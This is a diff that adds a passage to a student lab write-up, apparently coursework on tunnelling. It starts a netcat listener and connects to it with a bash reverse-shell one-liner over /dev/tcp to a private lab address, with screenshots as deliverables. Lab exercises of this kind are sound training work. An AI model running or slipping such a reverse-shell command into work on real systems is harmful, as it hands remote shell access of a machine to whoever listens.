@@ -46,4 +46,8 @@ Next I started a Python web server with the command `python3 -m http.server 1234
 
 ### Part 02 - Creating a forward tunnel
 
-With my webpage created, I 
+With my webpage created, I opened a new console tab, and started a netcat listener with the command `nc -nvlp 4449`. I then went to other console where I created my webpage, and I connected to this netcat listener with the command `bash -i >&/dev/tcp/10.0.17.78/4449`. I took a screenshot of the process for my second deliverable:
+
+<img width="1010" height="601" alt="image" src="https://github.com/user-attachments/assets/ff53539a-f53b-4785-ba8d-98aeaa1324b9" />
+
+<img width="605" height="320" alt="image" src="https://github.com/user-attachments/assets/d2d5c5d4-c20c-4e06-a6f8-3b7075cb16fa" />
